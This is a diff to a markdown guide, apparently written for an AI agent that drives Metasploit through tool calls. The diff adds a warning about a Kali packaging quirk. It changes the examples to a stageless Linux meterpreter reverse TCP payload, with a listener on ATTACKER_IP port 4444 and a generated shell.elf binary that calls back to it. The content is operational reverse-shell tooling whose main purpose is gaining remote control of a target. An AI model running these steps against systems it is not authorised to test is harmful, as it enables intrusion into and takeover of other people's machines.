@@ -138,17 +138,27 @@ msf_module_info(module_type="exploit", module_name="multi/handler") → details 
 
 **Only use this path when you specifically need MSF post-exploitation modules.**
 
+> **⚠️ Kali quirk (verified 2026-12):** the Kali `metasploit-framework`
+> package ships **no prebuilt Linux meterpreter stager/stage binaries**
+> (`data/meterpreter/` holds only the macOS stages and metsvc.exe).
+> Staged payloads like `linux/x64/meterpreter/reverse_tcp` therefore come
+> out as ~250-byte stage-less stubs that never call back — via msfvenom and
+> via `msf_generate_payload` alike. **Use the stageless variant instead:**
+> `linux/x64/meterpreter_reverse_tcp` (~1.1 MB, self-contained). If a
+> generated payload is suspiciously small (< 10 KB for meterpreter), you
+> hit this bug — regenerate stageless.
+
 ```bash
 # 1. Start a handler FIRST
 msf_start_listener(
-  payload="linux/x64/meterpreter/reverse_tcp",
+  payload="linux/x64/meterpreter_reverse_tcp",
   lhost="ATTACKER_IP",
   lport=4444
 )
 
-# 2. Generate payload
+# 2. Generate payload (stageless — see the Kali quirk note above)
 msf_generate_payload(
-  payload_type="linux/x64/meterpreter/reverse_tcp",
+  payload_type="linux/x64/meterpreter_reverse_tcp",
   format="elf",
   filename="shell.elf",
   options={ LHOST: "ATTACKER_IP", LPORT: "4444" }
